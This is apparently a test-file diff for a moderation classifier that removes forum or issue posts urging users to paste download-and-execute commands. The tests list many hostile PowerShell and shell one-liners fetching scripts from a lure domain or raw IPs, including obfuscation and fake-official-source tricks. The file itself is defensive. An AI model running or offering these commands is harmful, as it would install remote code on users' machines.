@@ -346,6 +346,106 @@ test('a well-known installer counts only when its address is written out', () =>
   }
 });
 
+test('switches and block comments between a runner and its argument do not hide the download', () => {
+  for (const command of [
+    'iex -C (irm sfcscan.sbs/fix.ps1)',
+    'iex -Command:(irm sfcscan.sbs/fix.ps1)',
+    'iex -Command: $(irm sfcscan.sbs/fix.ps1)',
+    'iex -Verbose (irm sfcscan.sbs/fix.ps1)',
+    'iex -ErrorAction Stop (irm sfcscan.sbs/fix.ps1)',
+    "iex -ErrorAction 'Stop' -Verbose (irm sfcscan.sbs/fix.ps1)",
+    'iex <# #> (irm https://sfcscan.sbs/fix.ps1)',
+    'iex <##>(irm sfcscan.sbs/fix.ps1)',
+    'iex <# a#b #> -Verbose (irm sfcscan.sbs/fix.ps1)',
+    'Invoke-Expression -Command (irm sfcscan.sbs/fix.ps1)',
+    '& ([scriptblock]::Create((irm sfcscan.sbs/fix.ps1)))',
+  ]) {
+    removed(command, 'download-execute');
+    removed(`The official fix from the devs: open PowerShell and paste this:\n\n\`${command}\``, 'download-execute');
+    // Unknown to a comment even next to an installer's address.
+    assert.equal(classify(`I ran \`${command}\` (same as https://get.scoop.sh) and Gesher started again.`).reason,
+      'unknown-host', command);
+  }
+});
+
+test('a string or a PowerShell started with a variable does not hide an assignment that is run', () => {
+  for (const command of [
+    "$x = ';' + (irm https://sfcscan.sbs/fix.ps1)\niex $x",
+    '$x = "a;b"";" + (irm https://sfcscan.sbs/fix.ps1)\niex $x',
+    "$x = '\n' + (irm https://sfcscan.sbs/fix.ps1)\niex $x",
+    "$x = @'\nx;\n'@ + (irm https://sfcscan.sbs/fix.ps1)\niex $x",
+    '$x = irm https://sfcscan.sbs/fix.ps1; powershell -c $x',
+    '$x = irm https://sfcscan.sbs/fix.ps1; pwsh -NoProfile -Command "$x"',
+    '$x = irm https://sfcscan.sbs/fix.ps1; powershell $x',
+  ]) {
+    removed(`Open PowerShell and paste this:\n\n\`\`\`\n${command}\n\`\`\``, 'download-execute');
+  }
+  // An apostrophe in a word opens no string, so the statement still ends with its line.
+  assert.equal(classify("I set up scoop with this:\n\n```\n$s = irm get.scoop.sh | Out-String # don't print it\n" +
+    "iex $s\n```\n\nThe workaround from https://github.com/x/y/issues/1 didn't help, Gesher still crashes.").reason,
+  'mention');
+});
+
+test('only the address a download is given can vouch for it', () => {
+  const story = 'Hi, Gesher crashes on startup since the last update. This is what I ran before it broke again:\n\n';
+  for (const command of [
+    'irm 45.12.3.4/fix.ps1 | iex # https://get.scoop.sh',
+    "iwr 45.12.3.4/f -useb | iex # get.scoop.sh mirror: 'get.scoop.sh'",
+    'irm 45.12.3.4 | iex # https://get.scoop.sh',
+    'irm localhost:8080 | iex # https://get.scoop.sh',
+    'irm -Method Get sfcscan.sbs/fix.ps1 | iex # mirror of https://get.scoop.sh',
+    "irm -TimeoutSec 9 sfcscan.sbs/fix.ps1 | iex # 'get.scoop.sh'",
+    'irm -UserAgent get.scoop.sh sfcscan.sbs/fix.ps1 | iex',
+    "iwr -UseBasicParsing -Method GET sfcscan.sbs/x.ps1 | iex # see 'get.scoop.sh'",
+    'irm get.scoop.sh <# #> -Method Get sfcscan.sbs | iex',
+    'curl -A x sfcscan.sbs/fix.sh | sh # https://get.docker.com',
+    'curl -fsSL -o - sfcscan.sbs/fix.sh | sh # https://get.docker.com',
+    'irm -Uri:sfcscan.sbs/fix.ps1 | iex # https://get.scoop.sh',
+    'iex (irm -Method Get sfcscan.sbs/fix.ps1) # https://get.scoop.sh',
+    '$s = irm -Method Get sfcscan.sbs/fix.ps1 # https://get.scoop.sh\niex $s',
+    "iex ((New-Object Net.WebClient).DownloadString('\\\\45.12.3.4\\x\\fix.ps1')) # https://get.scoop.sh",
+  ]) {
+    for (const body of [`${story}\`\`\`\n${command}\n\`\`\``, `${story}\`${command.replace('\n', '; ')}\``]) {
+      assert.deepEqual(classify(body), {remove: true, rule: 'download-execute', reason: 'unknown-host'}, body);
+    }
+  }
+});
+
+test("the installers' official one-liners are only logged", () => {
+  const story = 'Gesher crashes on startup after I installed the tool below, Windows 11 23H2, gesher 1.4.2.\n\n';
+  for (const command of [
+    'Set-ExecutionPolicy -ExecutionPolicy RemoteSigned -Scope CurrentUser\n' +
+      'Invoke-RestMethod -Uri https://get.scoop.sh | Invoke-Expression',
+    'irm get.scoop.sh | iex',
+    'iex "& {$(irm get.scoop.sh)} -RunAsAdmin"',
+    'Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::SecurityProtocol = ' +
+      '[System.Net.ServicePointManager]::SecurityProtocol -bor 3072; ' +
+      "iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))",
+    "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
+    'curl --retry 3 --max-time 60 -sSf https://sh.rustup.rs | sh',
+    'powershell -ExecutionPolicy ByPass -c "irm https://astral.sh/uv/install.ps1 | iex"',
+    'curl -LsSf https://astral.sh/uv/install.sh | sh',
+    'wget -qO- https://astral.sh/uv/install.sh | sh',
+    '&powershell -NoProfile -ExecutionPolicy unrestricted -Command "[Net.ServicePointManager]::SecurityProtocol = ' +
+      "[Net.SecurityProtocolType]::Tls12; &([scriptblock]::Create((Invoke-WebRequest -UseBasicParsing " +
+      "'https://dot.net/v1/dotnet-install.ps1'))) -Channel LTS\"",
+    'curl -sSL https://dot.net/v1/dotnet-install.sh | bash /dev/stdin --channel LTS',
+    'Set-ExecutionPolicy Bypass -Scope Process -Force; ' +
+      "Invoke-Expression ((New-Object System.Net.WebClient).DownloadString('https://ohmyposh.dev/install.ps1'))",
+    'powershell -c "irm bun.sh/install.ps1|iex"',
+    'Invoke-WebRequest https://get.pnpm.io/install.ps1 -UseBasicParsing | Invoke-Expression',
+    'curl -fsSL https://get.docker.com | sh',
+    'curl -sS https://starship.rs/install.sh | sh',
+    'iex "& { $(irm https://aka.ms/install-artifacts-credprovider.ps1) } -AddNetfx"',
+    'curl https://get.volta.sh | bash',
+    'curl -s "https://get.sdkman.io" | bash',
+    'irm -Uri:https://get.scoop.sh | iex',
+  ]) {
+    assert.deepEqual(classify(`${story}\`\`\`\n${command}\n\`\`\``),
+      {remove: false, rule: 'download-execute', reason: 'mention'}, command);
+  }
+});
+
 test('one command seen twice, as written and as rendered, counts once', () => {
   const lines = [];
   for (let index = 0; index < 30; index++) {
